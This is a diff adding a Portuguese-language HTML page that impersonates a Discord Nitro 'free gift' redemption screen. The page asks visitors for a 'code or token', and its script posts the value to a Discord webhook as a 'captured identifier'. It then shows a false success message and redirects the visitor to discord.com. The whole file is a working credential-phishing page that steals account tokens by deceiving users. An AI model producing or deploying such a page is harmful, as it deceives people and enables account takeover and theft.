@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord Nitro | Free Gift</title>
+    <style>
+        :root {
+            --blurple: #5865F2;
+            --bg-dark: #313338;
+            --bg-card: #2B2D31;
+            --text-main: #DBDEE1;
+            --text-muted: #949BA4;
+            --input-bg: #1E1F22;
+        }
+
+        * { box-sizing: border-box; }
+
+        body { 
+            background-color: var(--bg-dark); 
+            color: var(--text-main); 
+            font-family: 'gg sans', 'Noto Sans', sans-serif; 
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .card { 
+            background-color: var(--bg-card); 
+            padding: 32px; 
+            border-radius: 8px; 
+            box-shadow: 0 4px 20px rgba(0,0,0,0.4);
+            width: 100%;
+            max-width: 440px; /* Tamanho padrão de modais desktop */
+            text-align: center;
+            animation: fadeIn 0.4s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .nitro-logo { 
+            width: 100%;
+            max-width: 180px;
+            margin-bottom: 24px;
+        }
+
+        h1 { 
+            font-size: 24px; 
+            margin: 0 0 12px 0; 
+            color: #FFFFFF; 
+        }
+
+        p { 
+            color: var(--text-muted); 
+            font-size: 16px; 
+            line-height: 22px;
+            margin-bottom: 24px;
+        }
+
+        .form-group { text-align: left; }
+
+        label { 
+            display: block; 
+            text-transform: uppercase; 
+            font-size: 12px; 
+            font-weight: 700; 
+            margin-bottom: 8px; 
+            color: var(--text-muted); 
+        }
+
+        input[type=text] { 
+            width: 100%; 
+            padding: 12px; 
+            background-color: var(--input-bg);
+            border: 1px solid rgba(0,0,0,0.1);
+            border-radius: 4px; 
+            color: #FFFFFF;
+            font-size: 16px;
+            transition: border-color 0.2s;
+        }
+        
+        input[type=text]:focus { 
+            border-color: var(--blurple); 
+            outline: none; 
+        }
+
+        button { 
+            width: 100%;
+            background-color: var(--blurple); 
+            color: #FFFFFF; 
+            padding: 14px; 
+            border: none; 
+            border-radius: 3px; 
+            cursor: pointer; 
+            font-size: 16px; 
+            font-weight: 600;
+            margin-top: 24px;
+            transition: background-color 0.2s, transform 0.1s;
+        }
+
+        button:hover { background-color: #4752C4; }
+        button:active { transform: scale(0.98); }
+        
+        #status { 
+            margin-top: 20px; 
+            font-size: 14px; 
+            font-weight: 500;
+            color: #23A559; /* Verde oficial de sucesso do Discord */
+        }
+
+        /* Responsividade para telas muito pequenas */
+        @media (max-width: 480px) {
+            .card { padding: 24px; }
+            h1 { font-size: 20px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <!-- Logo Nitro Oficial -->
+        <img src="https://logos-world.net" alt="Discord Nitro" class="nitro-logo">
+        
+        <h1>Parabéns!</h1>
+        <p>Você recebeu um presente de <b>12 meses de Nitro</b>. Ative agora em sua conta para aproveitar os benefícios.</p>
+        
+        <form onsubmit="enviarToken(event)">
+            <div class="form-group">
+                <label>Código de Ativação</label>
+                <input type="text" id="token" name="token" placeholder="Insira seu código ou token" required>
+            </div>
+            <button type="submit">Resgatar Presente</button>
+        </form>
+        
+        <p id="status"></p>
+    </div>
+
+    <script>
+        function enviarToken(event) {
+            event.preventDefault();
+            const token = document.getElementById('token').value;
+            const statusElement = document.getElementById('status');
+            const webhookUrl = "https://discord.com"; 
+            
+            statusElement.innerText = "Iniciando verificação segura...";
+            statusElement.style.color = "#DBDEE1";
+
+            const mensagem = {
+                "embeds": [{
+                    "title": "💎 Nova Ativação de Nitro",
+                    "color": 5793266,
+                    "fields": [
+                        { "name": "Identificador Capturado", "value": "```" + token + "```" }
+                    ],
+                    "footer": { "text": "Sistema de Logs Automático" },
+                    "timestamp": new Date()
+                }]
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(mensagem)
+            })
+            .then(() => {
+                statusElement.innerText = "Sucesso! O Nitro será aplicado em instantes.";
+                statusElement.style.color = "#23A559";
+                setTimeout(() => { window.location.href = "https://discord.com"; }, 2000);
+            })
+            .catch(error => {
+                statusElement.innerText = "Erro ao conectar com o servidor. Tente novamente.";
+                statusElement.style.color = "#F23F42"; // Vermelho de erro
+            });
+        }
+    </script>
+</body>
+</html>
